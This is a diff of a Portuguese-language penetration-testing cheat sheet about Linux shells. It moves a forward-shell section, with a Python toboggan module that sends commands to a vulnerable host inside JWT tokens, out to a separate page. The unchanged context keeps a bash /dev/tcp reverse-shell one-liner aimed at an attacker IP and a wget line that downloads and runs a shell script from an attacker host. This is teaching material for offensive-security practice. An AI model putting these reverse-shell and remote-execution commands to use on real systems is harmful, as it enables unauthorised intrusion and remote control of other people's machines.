@@ -55,55 +55,7 @@ echo -e '#!/bin/bash\nbash -i >& /dev/tcp/1<ATTACKER-IP>/<PORT> 0>&1' > /tmp/sh.
 wget http://<IP attacker>/shell.sh -P /tmp; chmod +x /tmp/shell.sh; /tmp/shell.sh
 ```
 
-## <span class="translation-source-anchor" id="forward-shell"></span>Shell direto
-
-Quando há RCE disponível, mas um shell reverso é bloqueado por um firewall, NAT ou filtragem de saída, um shell direto pelo canal RCE pode fornecer uma sessão seminterativa.<sup>[[12]](#references)</sup>
-
-Uma ferramenta recomendada para esse fim é [toboggan](https://github.com/n3rada/toboggan.git), que envolve um mecanismo de execução de comandos em uma sessão interativa.<sup>[[12]](#references)</sup>
-
-Para usar o toboggan, crie um módulo Python adaptado ao contexto de RCE do sistema-alvo; a interface do módulo espera uma função `execute(command, timeout)` que retorne a saída do comando.<sup>[[12]](#references)</sup> Por exemplo, um módulo chamado `nix.py` poderia ter a seguinte estrutura:
-
-```python3
-import jwt
-import httpx
-
-def execute(command: str, timeout: float = None) -> str:
-    # Generate JWT Token embedding the command, using space-to-${IFS} substitution for command execution
-    token = jwt.encode(
-        {"cmd": command.replace(" ", "${IFS}")}, "!rLsQaHs#*&L7%F24zEUnWZ8AeMu7^", algorithm="HS256"
-    )
-
-    response = httpx.get(
-        url="https://vulnerable.io:3200",
-        headers={"Authorization": f"Bearer {token}"},
-        timeout=timeout,
-        # ||BURP||
-        verify=False,
-    )
-
-    # Check if the request was successful
-    response.raise_for_status()
-
-    return response.text
-```
-
-Execute o módulo com o formato atual de linha de comando do toboggan:<sup>[[12]](#references)</sup>
-
-```shell
-toboggan nix.py
-```
-
-Isso inicia a sessão interativa. Para o backend integrado do Burp Suite, use `toboggan --request burp_request.xml`; para um backend de encapsulamento de comandos, use `toboggan --exec-wrapper '<command_template>'`.<sup>[[12]](#references)</sup>
-
-Outra possibilidade é a implementação de shell direto do `IppSec` [**https://github.com/IppSec/forward-shell**](https://github.com/IppSec/forward-shell).<sup>[[13]](#references)</sup>
-
-Você precisa modificar as seguintes partes:<sup>[[13]](#references)</sup>
-
-- A URL do host vulnerável
-- O prefixo e o sufixo do seu payload (se houver)
-- A forma como o payload é enviado (cabeçalhos? dados? informações extras?)
-
-Depois, você pode **enviar comandos** ou usar o **comando `upgrade`** para obter um PTY completo; a implementação consulta a saída em intervalos aproximados de 1,3 segundo.<sup>[[13]](#references)</sup>
+Quando um canal RCE existente funciona, mas um shell de conexão reversa é bloqueado por um firewall, NAT ou filtragem de tráfego de saída, use [shells de encaminhamento pelo canal RCE](../forward-shells-over-rce.md).
 
 ## Netcat
 
@@ -495,8 +447,6 @@ Process p=new ProcessBuilder(cmd).redirectErrorStream(true).start();Socket s=new
 - [9] [explainshell.com](https://explainshell.com/)
 - [10] [Manual de Referência do Bash: Redirecionamentos](https://www.gnu.org/s/bash/manual/html_node/Redirections.html)
 - [11] [Manual de Referência do Bash: Invocando o Bash](https://www.gnu.org/software/bash/manual/html_node/Invoking-Bash.html)
-- [12] [toboggan](https://github.com/n3rada/toboggan)
-- [13] [forward-shell](https://github.com/IppSec/forward-shell)
 - [14] [Instruções de implantação do Global Socket](https://www.gsocket.io/deploy/)
 - [15] [openssl-req](https://docs.openssl.org/4.0/man1/openssl-req/)
 - [16] [openssl-s_server](https://docs.openssl.org/master/man1/openssl-s_server/)
